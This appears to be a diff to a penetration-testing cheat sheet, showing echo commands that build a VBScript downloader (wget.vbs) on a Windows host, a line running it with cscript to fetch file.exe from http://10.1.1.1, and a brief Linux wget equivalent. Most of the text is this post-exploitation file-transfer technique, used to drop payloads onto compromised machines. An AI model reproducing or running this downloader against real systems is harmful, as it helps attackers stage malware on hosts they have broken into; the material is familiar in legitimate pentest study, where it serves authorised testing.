@@ -92,25 +92,48 @@ echo Const HTTPREQUEST_PROXYSETTING_DIRECT = 1 >> wget.vbs &nbsp;
 echo Const HTTPREQUEST_PROXYSETTING_PROXY = 2 >> wget.vbs &nbsp;
 
 echo Dim http,varByteArray,strData,strBuffer,lngCounter,fs,ts >> wget.vbs &nbsp;
+
 echo Err.Clear >> wget.vbs &nbsp;
+
 echo Set http = Nothing >> wget.vbs &nbsp;
+
 echo Set http = CreateObject("WinHttp.WinHttpRequest.5.1") >> wget.vbs &nbsp;
+
 echo If http Is Nothing Then Set http = CreateObject("WinHttp.WinHttpRequest") >> wget.vbs &nbsp;
+
 echo If http Is Nothing Then Set http = CreateObject("MSXML2.ServerXMLHTTP") >> wget.vbs &nbsp;
+
 echo If http Is Nothing Then Set http = CreateObject("Microsoft.XMLHTTP") >> wget.vbs &nbsp;
+
 echo http.Open "GET",strURL,False >> wget.vbs &nbsp;
+
 echo http.Send >> wget.vbs &nbsp;
+
 echo varByteArray = http.ResponseBody >> wget.vbs &nbsp;
+
 echo Set http = Nothing >> wget.vbs &nbsp;
+
 echo Set fs = CreateObject("Scripting.FileSystemObject") >> wget.vbs &nbsp;
+
 echo Set ts = fs.CreateTextFile(StrFile,True) >> wget.vbs &nbsp;
+
 echo strData = "" >> wget.vbs &nbsp;
+
 echo strBuffer = "" >> wget.vbs &nbsp;
+
 echo For lngCounter = 0 to UBound(varByteArray) >> wget.vbs &nbsp;
+
 echo ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1,1))) >> wget.vbs &nbsp;
+
 echo Next >> wget.vbs &nbsp;
+
 echo ts.Close >> wget.vbs &nbsp;
 
 ###### Execute
 cscript wget.vbs http://10.1.1.1/file.exe file.exe
 
+##### In Linux Environment
+
+wget http://target/file.exe
+
+nano/vi the file and copy paste in.
